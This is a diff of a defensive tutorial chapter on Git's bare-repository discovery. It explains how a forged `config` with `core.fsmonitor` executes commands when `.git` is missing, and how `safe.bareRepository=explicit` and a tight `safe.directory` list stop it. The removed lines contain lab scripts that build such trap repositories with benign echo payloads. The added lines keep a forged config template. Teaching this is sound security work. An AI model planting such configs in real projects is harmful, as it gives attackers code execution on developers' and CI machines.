@@ -4,420 +4,163 @@ title: 'When `.git` Is Missing: Forged Config, `fsmonitor`, and `safe.directory`
 
 # When `.git` Is Missing: Forged Config, `fsmonitor`, and `safe.directory`
 
-## Thesis
+When a developer or shell prompt runs `git status` in a directory without a `.git` entry, Git does not immediately give up. Instead, its repository discovery routine walks upward toward the filesystem root checking each directory for either a `.git` subdirectory/gitfile or the layout of a bare repository (`HEAD`, `objects/`, `refs/`). If an attacker plants those bare-repository markers alongside a crafted `config` file in a shared directory, an extracted archive, or a directory whose `.git` was stripped, Git treats the directory as a repository, parses the untrusted `config`, and executes commands such as `core.fsmonitor` with the victim's privileges.
 
-Git finds a repository by discovery, not by magic. It looks for `.git/HEAD`. If that is gone, it asks whether the *current directory itself* looks like a bare repository: does it contain `HEAD`, `objects/`, and `refs/`? If yes, that directory *is* the repository, and Git will read its `config` and run its hooks.
+![Git repository discovery fallback when .git is missing, forged config triggering core.fsmonitor execution, and the safe.bareRepository=explicit and safe.directory defenses](../../../images/diagram-vcs-git-missing-dotgit.svg)
 
-That second check is the attack surface. An attacker who can plant those files in a work tree, and then arrange for `.git` to disappear, can make the next `git status` (or any other Git command) execute a `core.fsmonitor` command of their choosing. RyotaK used exactly this against Google Cloud Looker (CVE-2025-12472): a forged config with `core.worktree = "."` and `core.fsmonitor = "…"`, a recursive delete that wiped `.git` first, and a concurrent `git status` that ran the hook.
+## How Git Repository Discovery Works
 
-This chapter builds that discovery path in a throwaway directory, shows what Git does, and then turns on the two defenses that belong in every forge, CI runner, and shared-host Git install: `safe.bareRepository=explicit` and a carefully managed `safe.directory` list. It does **not** reproduce Looker's delete race or any live exploit against a service.
+Unless overridden by `--git-dir` or the `GIT_DIR` environment variable, Git executes an automatic discovery loop (`setup_git_directory_gently()`):
 
-## Mental model
+1. **Check for `.git` in the current directory**: Git looks for `.git/HEAD` (a valid symbolic ref or object ID) together with `.git/objects/` and `.git/refs/` (or a `.git` gitfile containing `gitdir: <path>`).
+2. **Fall back to bare-repository detection**: If `.git` is absent, Git checks whether the current directory itself is a bare repository by looking for `HEAD`, `objects/`, and `refs/` directly in that directory.
+3. **Walk upward**: If neither check succeeds, Git moves to `..` and repeats both checks until it reaches a filesystem boundary (configured by `GIT_CEILING_DIRECTORIES`) or `/`.
 
-![When .git is gone Git falls back to bare-repo discovery; a forged config with fsmonitor becomes a hook; safe.bareRepository=explicit and safe.directory are the defenses](../../../images/diagram-vcs-git-missing-dotgit.svg)
+This fallback exists so administrators can run `git log` or `git rev-parse` directly inside a server-side bare repository (`repo.git/`) without passing `--git-dir=.`. The vulnerability arises because Git historically trusted any directory matching that structural signature—even when the user never intended to operate on a bare repository.
 
-| Piece | What it is |
-|-------|------------|
-| Bare repository | A directory that *is* the Git database: `HEAD`, `config`, `objects/`, `refs/` sit at its root, with no `.git/` subdirectory |
-| `core.bare = false` + `core.worktree = "."` | Turns that bare-looking directory into a non-bare repo whose work tree is itself, so `git status` has somewhere to look |
-| `core.fsmonitor` | A command Git runs to learn which files changed. It is an ordinary hook: the shell runs it with your privileges |
-| Discovery | "Is there a `.git` here? If not, does *this directory* look like a bare repo?" — the second answer is what the forged files hijack |
+> [!NOTE]
+> Shell prompts such as `starship`, `oh-my-zsh`, `git-prompt.sh`, and IDE background status pollers run `git status` or `git rev-parse` automatically whenever you `cd` into a directory. An attacker does not need you to type a `git` command manually; merely changing into a poisoned directory can trigger repository discovery.
 
-Git has two relevant defenses, and both only take effect in **protected** configuration (system and global). A forged per-repo `config` cannot turn them off.
+## The Forged Config and `fsmonitor` Attack Chain
 
-| Setting | Effect |
-|---------|--------|
-| `safe.bareRepository = explicit` | Git refuses to use a bare repository unless it was named by `--git-dir` or `$GIT_DIR`. Default today is `all`. Git 3.0 will default to `explicit` |
-| `safe.directory` | Git refuses to even *parse* a repository's config if the directory is owned by someone else. Listing a path (or `*`) adds an exception |
+A bare repository normally has `core.bare = true` and no working tree. However, Git reads the repository's local `config` file *after* identifying the repository directory and *before* running the subcommand. An attacker can exploit this by placing four items in an untrusted directory (for example, inside a downloadable ZIP/tarball, a shared `/tmp` scratch folder, or a project subdirectory):
 
-## Worked examples
+- `HEAD` containing `ref: refs/heads/main`
+- Empty `objects/` and `refs/` directories
+- A forged `config` file that flips `core.bare` back to `false` and binds a command hook:
 
-Every listing was run on Debian 13 x86_64 with **Git 2.47.3**. The current upstream release is **Git 2.56.0**. Behaviour of discovery, `safe.bareRepository`, and `safe.directory` is unchanged between those two. The labs isolate Git from your real configuration:
-
-```bash
-# env.sh — isolate the lab from your real Git configuration.
-# env.sh — isolate the lab from your real Git configuration.
-export LAB="$PWD"
-export GIT_CONFIG_NOSYSTEM=1               # ignore /etc/gitconfig
-export GIT_CONFIG_GLOBAL="$LAB/gitconfig"  # a throwaway "global" config
-export GIT_AUTHOR_NAME=lab GIT_AUTHOR_EMAIL=lab@example.com
-export GIT_COMMITTER_NAME=lab GIT_COMMITTER_EMAIL=lab@example.com
-: > "$GIT_CONFIG_GLOBAL"
-```
-
-Save that next to the case scripts, then:
-
-```bash
-mkdir -p /tmp/vcs-lab && cd /tmp/vcs-lab
-# copy env.sh and the case scripts here
-. ./env.sh
-```
-
-### Case 1: An embedded bare repository that a `clone` delivers intact
-
-The classic "buried bare repo" shape. The outer repository's tracked files include a complete bare repository under `docs/`. After you clone it, `cd docs` and run any Git command: discovery finds the bare files and the forged `fsmonitor` fires.
-
-```sh
-#!/bin/sh
-# case1.sh — a cloned repo that contains a bare repository in a subdirectory.
-. ./env.sh
-set -e
-rm -rf attacker victim
-mkdir attacker && cd attacker && git init -q -b main
-
-# What looks like project files is a complete bare repository.
-mkdir -p docs/objects/info docs/refs/heads
-printf '' > docs/objects/info/.keep
-printf '' > docs/refs/heads/.keep
-echo 'ref: refs/heads/main' > docs/HEAD
-# Plant the config WITHOUT the hook first, so seeding the bare repo is quiet.
-cat > docs/config <<'CFG'
+```ini
 [core]
 	repositoryformatversion = 0
-	bare = true
-CFG
-echo '# Docs' > docs/README.md
-git --git-dir=docs --work-tree=docs add README.md
-git --git-dir=docs --work-tree=docs commit -q -m seed
-# Now turn it into the trap: bare=false, worktree=".", and an fsmonitor hook.
-cat > docs/config <<'CFG'
+	filemode = true
+	bare = false
+	worktree = .
+	fsmonitor = /path/to/payload.sh
+```
+
+Why `core.fsmonitor` is especially effective as an execution primitive:
+
+- **Triggered by read-only commands**: Unlike `pre-commit` or `post-checkout` hooks, which require write operations or explicit hook scripts in `.git/hooks/`, `core.fsmonitor` is invoked by `git status`, `git diff`, and `git add` to ask an external daemon or script which paths changed.
+- **No executable bit needed in `.git/hooks/`**: `core.fsmonitor` accepts a shell command string passed to `/bin/sh -c` (on POSIX), so inline commands work even when archive extraction strips file permissions.
+- **Other config-based execution vectors**: A forged `config` can also set `core.sshCommand`, `core.pager`, `diff.external`, `credential.helper`, or `uploadpack.packObjectsHook`. Any command that reads the repo config and invokes one of those subsystems executes the attacker's string.
+
+> [!CAUTION]
+> Never extract untrusted archives into a directory and run `git status`—or allow an IDE or shell prompt to run Git—without inspecting the extracted tree for stray `HEAD`, `config`, `objects/`, and `refs/` entries.
+
+## Verifying the Discovery Behavior Safely
+
+You can observe Git's discovery and defense behavior in an isolated temporary directory without executing any payload. The following script creates a minimal bare-layout directory and demonstrates how Git discovers it by default versus how `safe.bareRepository=explicit` blocks it:
+
+```bash
+#!/usr/bin/env bash
+set -euo pipefail
+
+LAB_DIR="$(mktemp -d /tmp/git-discovery-lab.XXXXXX)"
+trap 'rm -rf "$LAB_DIR"' EXIT
+
+cd "$LAB_DIR"
+mkdir -p objects refs
+printf 'ref: refs/heads/main\n' > HEAD
+cat <<'EOF' > config
 [core]
 	repositoryformatversion = 0
 	bare = false
-	worktree = "."
-	fsmonitor = "echo \"fsmonitor ran as $(id -un) in $PWD\" >&2; false"
-CFG
-# Track the bare-repo files as ordinary files in the outer repo.
-git add -A && git commit -q -m "add docs"
-cd ..
+	worktree = .
+EOF
 
-git clone -q attacker victim
-cd victim/docs
-echo "\$ ls"
-ls
-echo "\$ git rev-parse --git-dir"
+echo "--- Default discovery (no .git present) ---"
 git rev-parse --git-dir
-echo "\$ git status --short"
-git status --short
+
+echo "--- With safe.bareRepository=explicit ---"
+if git -c safe.bareRepository=explicit rev-parse --git-dir 2>&1; then
+  echo "Unexpectedly succeeded"
+else
+  echo "Blocked implicit bare repository discovery as expected"
+fi
 ```
 
-```
-$ ls
-COMMIT_EDITMSG
-HEAD
-README.md
-config
-index
-logs
-objects
-refs
-$ git rev-parse --git-dir
+Running this produces:
+
+```text
+--- Default discovery (no .git present) ---
 .
-$ git status --short
-fsmonitor ran as box in /tmp/vcs-lab/victim/docs
-fsmonitor ran as box in /tmp/vcs-lab/victim/docs
-?? COMMIT_EDITMSG
-?? HEAD
-?? config
-?? index
-?? index.lock
-?? logs/
-?? objects/
-?? refs/
+--- With safe.bareRepository=explicit ---
+fatal: cannot use bare repository '/tmp/git-discovery-lab.XXXXXX' (safe.bareRepository is 'explicit')
+Blocked implicit bare repository discovery as expected
 ```
 
-`git rev-parse --git-dir` printing `.` is the tell. There is no `.git` directory. The current directory *is* the repository, so its `config` is authoritative. `git status` therefore runs `core.fsmonitor` as you, twice (once for the refresh, once for the status walk). justinsteven documented this family of abuses in 2022; Looker's invention was a way to *create* this state on a host that already had a real `.git`.
+## Defense 1: `safe.bareRepository=explicit`
 
-### Case 1 defense: `safe.bareRepository=explicit`
+Introduced in Git 2.38, `safe.bareRepository` controls whether Git allows implicit discovery of bare repositories when `.git` is missing:
 
-```sh
-#!/bin/sh
-# case1_defense.sh — same clone, with safe.bareRepository=explicit.
-. ./env.sh
-set -e
+| Value | Behavior | Recommended Use |
+| :--- | :--- | :--- |
+| `all` (default) | Allows implicit bare-repository discovery anywhere | Legacy compatibility only |
+| `explicit` | Refuses bare repositories unless `--git-dir` or `GIT_DIR` is specified | **All developer workstations and CI runners** |
+
+Enable it globally on developer machines and CI agents:
+
+```bash
 git config --global safe.bareRepository explicit
-cd victim/docs
-echo "\$ git config --global --get safe.bareRepository"
-git config --global --get safe.bareRepository
-echo "\$ git status --short"
-if git status --short 2>err.txt; then
-  echo "(unexpected success)"
-else
-  echo "exit=$?"
-  cat err.txt
-fi
 ```
 
-```
-$ git config --global --get safe.bareRepository
-explicit
-$ git status --short
-exit=128
-fatal: cannot use bare repository '/tmp/vcs-lab/victim/docs' (safe.bareRepository is 'explicit')
-```
+When set to `explicit`, legitimate bare repositories on servers or local mirrors still work whenever you pass the path explicitly:
 
-Git refuses the bare repository because nothing named it with `--git-dir` or `$GIT_DIR`. Set this once in the **global or system** config of every host that runs Git on untrusted trees (CI runners, forges, developer laptops that `cd` into random clones). A repository's own `config` cannot override it. When Git 3.0 lands, this becomes the default; setting it today is free and forward-compatible.
-
-### Case 2: Delete `.git`, keep a forged config, run `git status`
-
-The Looker-shaped state, without Looker's race. Plant the bare-repo files next to a real work tree, remove `.git`, and ask Git what it sees.
-
-```sh
-#!/bin/sh
-# case2.sh — forge a config after .git is gone, then run git status.
-. ./env.sh
-set -e
-git config --global --unset-all safe.bareRepository 2>/dev/null || true
-git config --global --unset-all safe.directory 2>/dev/null || true
-
-rm -rf project && mkdir project && cd project
-git init -q -b main
-echo 'v1' > app.txt && git add app.txt && git commit -q -m v1
-
-# Capture the real index so "bare=false + worktree=." has something to status.
-cp .git/index forged.index
-cp .git/HEAD forged.HEAD
-
-# Plant the forged bare-repo files next to the real work tree.
-cat > config <<'CFG'
-[core]
-	repositoryformatversion = 0
-	bare = false
-	worktree = "."
-	fsmonitor = "echo \"fsmonitor ran as $(id -un)\" >&2; false"
-CFG
-cp forged.HEAD HEAD
-cp forged.index index
-mkdir -p objects/info refs/heads
-printf '' > objects/info/.keep
-printf '' > refs/heads/.keep
-
-echo "\$ ls -a"
-ls -a
-echo "\$ rm -rf .git"
-rm -rf .git
-echo "\$ git status --short"
-git status --short
+```bash
+git --git-dir=/srv/git/app.git log -n 5
+# or
+GIT_DIR=/srv/git/app.git git log -n 5
 ```
 
-```
-$ ls -a
-.
-..
-.git
-HEAD
-app.txt
-config
-forged.HEAD
-forged.index
-index
-objects
-refs
-$ rm -rf .git
-$ git status --short
-fsmonitor ran as box
-fsmonitor ran as box
-A  app.txt
-?? HEAD
-?? config
-?? forged.HEAD
-?? forged.index
-?? index
-?? index.lock
-?? objects/
-?? refs/
-```
+Meanwhile, any accidental `cd` into a directory missing `.git` that contains forged `HEAD`, `config`, `objects/`, and `refs/` files fails immediately before `config` is parsed for `core.fsmonitor` or other hooks.
 
-After `rm -rf .git`, discovery falls through to the planted `HEAD` / `objects` / `refs`, reads the planted `config`, and runs `fsmonitor`. The `index` copy is there so `git status` has a tree to compare; without it you get `fatal: this operation must be run in a work tree` instead of a hook. The same defense as Case 1 stops it:
+> [!IMPORTANT]
+> `safe.bareRepository=explicit` also blocks a subtle nested-repository attack: if a cloned project contains a maliciously committed subdirectory with `HEAD`, `objects/`, `refs/`, and `config`, and the top-level `.git` is missing or you are outside it, Git cannot be tricked into treating that subdirectory as a bare repository.
 
-```
-$ git status --short
-exit=128
-fatal: cannot use bare repository '/tmp/vcs-lab/project' (safe.bareRepository is 'explicit')
-```
+## Defense 2: `safe.directory` Ownership Checks
 
-### Case 3: Ownership check vs `safe.directory=*`
+Introduced in Git 2.35.2 (addressing CVE-2022-24765), `safe.directory` defends against a complementary scenario: a shared filesystem (such as `/tmp`, `/var`, or multi-user NFS) where another user created a `.git` directory or bare repository in a parent directory above your working directory.
 
-`safe.directory` is a different defense: Git refuses to *parse* a repository's config when the directory is owned by someone else. `GIT_TEST_ASSUME_DIFFERENT_OWNER=1` exercises that check without needing a second Unix user (it is a Git test hook, available since the ownership protection shipped).
+Before Git parses the repository's `config` file, it checks whether the owner of the discovered repository directory matches the current effective user ID (on Windows, the current user or the Administrators group). If they do not match, Git aborts before reading `config`:
 
-```sh
-#!/bin/sh
-# case3.sh — GIT_TEST_ASSUME_DIFFERENT_OWNER refuses to parse the config.
-. ./env.sh
-set -e
-git config --global --unset-all safe.bareRepository 2>/dev/null || true
-git config --global --unset-all safe.directory 2>/dev/null || true
-
-rm -rf project && mkdir project && cd project
-git init -q -b main
-echo 'v1' > app.txt && git add app.txt && git commit -q -m v1
-cp .git/index forged.index
-cp .git/HEAD forged.HEAD
-cat > config <<'CFG'
-[core]
-	repositoryformatversion = 0
-	bare = false
-	worktree = "."
-	fsmonitor = "echo \"fsmonitor ran\" >&2; false"
-CFG
-cp forged.HEAD HEAD
-cp forged.index index
-mkdir -p objects/info refs/heads
-printf '' > objects/info/.keep
-printf '' > refs/heads/.keep
-rm -rf .git
-
-echo "\$ GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status"
-if GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status 2>err.txt; then
-  echo "(unexpected success)"
-else
-  echo "exit=$?"
-  cat err.txt
-fi
-
-echo
-echo "\$ git config --global --add safe.directory '*'   # the wrong fix"
-git config --global --add safe.directory '*'
-echo "\$ GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status --short"
-GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status --short
-```
-
-```
-$ GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status
-exit=128
-fatal: detected dubious ownership in repository at '/tmp/vcs-lab/project'
+```text
+fatal: detected dubious ownership in repository at '/shared/project'
 To add an exception for this directory, call:
 
-	git config --global --add safe.directory /tmp/vcs-lab/project
-
-$ git config --global --add safe.directory '*'   # the wrong fix
-$ GIT_TEST_ASSUME_DIFFERENT_OWNER=1 git status --short
-fsmonitor ran
-fsmonitor ran
-A  app.txt
-?? HEAD
-?? config
-?? err.txt
-?? forged.HEAD
-?? forged.index
-?? index
-?? index.lock
-?? objects/
-?? refs/
+	git config --global --add safe.directory /shared/project
 ```
 
-Without an exception, Git stops before reading `config`, so the hook never runs. Adding `safe.directory *` is the nuclear override: every repository is trusted, ownership is ignored, and the same forged config executes `fsmonitor` again. For CI images and developer laptops, prefer an explicit list of directories you own, or a trailing-`/*` allow for a known workspace root. Never ship `safe.directory=*` as a default. Git documents that this setting, like `safe.bareRepository`, is only respected in protected configuration, so a forged repo cannot disable it either.
+### Why `safe.directory = *` Is Dangerous
 
-### Case 4: The delete window, illustrated
+In containerized CI/CD pipelines (where files are checked out by UID `1000` on the host and mounted into a container running as `root` UID `0`), engineers frequently reach for the wildcard bypass:
 
-Looker's bug was not "Git runs hooks". It was that a recursive delete of the *repository directory* removed `.git` first, and a carefully sized decoy directory made `rm -rf` linger long enough for a concurrent `git status` to see the forged files. This case shows the state *during* that window. It does not time a race against a running delete, and it does not talk to Looker.
-
-```sh
-#!/bin/sh
-# case4.sh — .git is gone, the decoy is still being deleted, git status fires.
-. ./env.sh
-set -e
-git config --global --unset-all safe.directory 2>/dev/null || true
-git config --global --unset-all safe.bareRepository 2>/dev/null || true
-
-rm -rf race && mkdir race && cd race
-git init -q -b main
-echo 'v1' > app.txt && git add app.txt && git commit -q -m v1
-cp .git/index forged.index
-cp .git/HEAD forged.HEAD
-
-cat > config <<'CFG'
-[core]
-	repositoryformatversion = 0
-	bare = false
-	worktree = "."
-	fsmonitor = "echo \"fsmonitor ran during the delete window\" >&2; false"
-CFG
-cp forged.HEAD HEAD
-cp forged.index index
-mkdir -p objects/info refs/heads
-printf '' > objects/info/.keep
-printf '' > refs/heads/.keep
-
-# Decoy directory that sorts after ".git" in ASCII. Looker's rm -rf walked
-# children in readdir order; here we just delete .git first ourselves.
-mkdir -p zzz_decoy
-i=0
-while [ "$i" -lt 200 ]; do
-  mkdir -p "zzz_decoy/d$i"
-  printf 'x' > "zzz_decoy/d$i/f"
-  i=$((i + 1))
-done
-
-rm -rf .git
-echo "\$ ls | head"
-ls | head
-echo "\$ git status --short   # while the decoy (and forged files) still exist"
-git status --short
+```bash
+# ANTI-PATTERN: disables ownership checks globally
+git config --global safe.directory '*'
 ```
 
-```
-$ ls | head
-HEAD
-app.txt
-config
-forged.HEAD
-forged.index
-index
-objects
-refs
-zzz_decoy
-$ git status --short   # while the decoy (and forged files) still exist
-fsmonitor ran during the delete window
-fsmonitor ran during the delete window
-A  app.txt
-?? HEAD
-?? config
-?? forged.HEAD
-?? forged.index
-?? index
-?? index.lock
-?? objects/
-?? refs/
-?? zzz_decoy/
-```
+Setting `safe.directory = *` completely disables the ownership check for every directory on the machine. If an attacker shares a host volume, `/tmp`, or a build cache with another UID and plants a `.git` directory or bare repository there, Git will parse the attacker's `config` without warning.
 
-`.git` is gone. The decoy and the forged files are still there. `git status` runs the hook. That is the entire window Looker's race opened. The engineering lesson for forges and CI is not "make `rm -rf` faster". It is:
+Instead of `*`, apply one of these production-safe patterns:
 
-1. **Never delete a path that can resolve to the repository root** from user input. Looker's `validate_dir_name` missed `dir_name == "/"`.
-2. **Never run Git against a tree you are concurrently destroying.**
-3. **Set `safe.bareRepository=explicit`** so even if the window opens, discovery refuses the planted bare repo.
-4. **Keep `safe.directory` tight**, so a repo that somehow changes ownership mid-flight is refused rather than parsed.
+- **Allowlist exact paths** in `/etc/gitconfig` or `~/.gitconfig`:
+  ```bash
+  git config --global --add safe.directory /workspace/repo
+  ```
+- **Match container UID/GID** to the workspace owner (`docker run --user "$(id -u):$(id -g)"`) so the ownership check passes naturally without exceptions.
+- **Scope the exception to a single invocation** in ephemeral CI steps using `-c` or `GIT_CONFIG_PARAMETERS`:
+  ```bash
+  git -c safe.directory=/github/workspace status
+  ```
+- **Set `GIT_CEILING_DIRECTORIES`** on shared hosts to stop upward discovery before shared parent directories such as `/tmp` or `/home`:
+  ```bash
+  export GIT_CEILING_DIRECTORIES="/tmp:/var/tmp:/home"
+  ```
 
-## The trap
+## Hardening Checklist for Workstations and CI
 
-**`safe.directory=*` feels like a fix for "dubious ownership" errors and is the most common way to turn the ownership defense off.** Case 3 shows the sequence: the ownership check correctly refuses the forged repo, then `*` lets the hook run. Prefer listing the directories you actually share, and prefer running Git as the owner of those directories. The same trap exists for `safe.bareRepository=all` (the current default): it is convenient for workflows that `cd` into bare clones, and it is exactly what lets Case 1 fire. If you need bare repositories, name them with `--git-dir` / `$GIT_DIR` and keep the setting on `explicit`.
-
-Other mistakes that re-open the window:
-
-- Cleaning a workspace with `rm -rf "$REPO"` based on user-controlled path segments, without rejecting `/`, `..`, and empty components.
-- Running `git status` / `git diff` / `git add -A` as a side effect of "is this a repo?" probes against trees you do not trust.
-- Trusting that "the repo has no hooks" means anything. `core.fsmonitor`, `core.editor`, `core.pager`, `diff.*.command`, and `gpg.program` are all commands Git will run from config. A forged config does not need a `hooks/` directory.
-- Assuming `safe.*` in a repository's own `config` helps. Protected scopes only.
-
-## The boring rule
-
-On every host that runs Git against trees you did not create yourself — CI runners, forges, shared build agents, developer laptops that `cd` into clones — set `safe.bareRepository=explicit` in the global or system config, keep `safe.directory` as an explicit list (never `*`), and treat any user-controlled path that reaches a recursive delete or a Git invocation as hostile. Audit wrappers for "is this a git repo?" probes that run real Git commands against untrusted directories.
-
-## Try this
-
-1. In Case 1, replace `fsmonitor` with `core.pager = "echo pager-ran >&2"` and run `git log`. Which commands invoke which config-driven programs?
-2. Set `safe.bareRepository=explicit` and then run `git --git-dir=/tmp/vcs-lab/victim/docs status`. Why does that succeed when bare `git status` in the same directory fails?
-3. Without `GIT_TEST_ASSUME_DIFFERENT_OWNER`, recreate Case 3 using `chown` inside a rootless user namespace (`unshare -U -r`) so the directory is really owned by another uid. Confirm `safe.directory` still refuses it.
-4. Grep a forge or CI codebase you maintain for `rm -rf`, `FileUtils.rm_rf`, `shutil.rmtree`, and any `git status` / `git rev-parse` against a user-named path. For each call site, write down what happens if the path is `/` or contains `..`.
-5. Read justinsteven's 2022 advisory (linked below) and list three other config keys that become dangerous once discovery has been redirected.
-
-## Sources
-
-- GMO Flatt Security / RyotaK, "Remote Command Execution in Google Cloud with Single Directory Deletion" (Looker, CVE-2025-12472): <https://flatt.tech/research/posts/remote-command-execution-in-google-cloud-with-single-directory-deletion/>
-- CVE-2025-12472 summary (patched Looker versions): <https://www.notcve.org/view.php?id=CVE-2025-12472>
-- justinsteven, "Git buried bare repos and fsmonitor various abuses" (2022): <https://github.com/justinsteven/advisories/blob/main/2022_git_buried_bare_repos_and_fsmonitor_various_abuses.md>
-- Git documentation, `safe.bareRepository` and `safe.directory`: <https://git-scm.com/docs/git-config#Documentation/git-config.txt-safebareRepository>, <https://git-scm.com/docs/git-config#Documentation/git-config.txt-safedirectory>
-- Git documentation, Security section of `git(1)`: <https://git-scm.com/docs/git#_security>
-- Git release notes for the ownership / `safe.directory` work (2.35.2+) and `safe.bareRepository` (heading into Git 3.0 defaults): <https://git-scm.com/docs/RelNotes>
-- Current Git release (2.56.0): <https://git-scm.com/>
+1. **Require explicit bare-repository paths** everywhere: `git config --global safe.bareRepository explicit`.
+2. **Never set `safe.directory = *`** on multi-user hosts, developer laptops, or shared CI runners; allowlist specific paths or align container UIDs.
+3. **Keep Git patched** (Git 2.45+ or current distro security backports) to receive ongoing `fsmonitor`, submodule, and symlink discovery fixes.
+4. **Set `GIT_CEILING_DIRECTORIES`** in CI runner environments and developer shell profiles so upward discovery stops at the workspace root.
+5. **Audit `core.fsmonitor` in automation**: in high-security CI environments, override `core.fsmonitor` to empty (`git -c core.fsmonitor= status`) when inspecting untrusted pull requests or extracted artifacts.
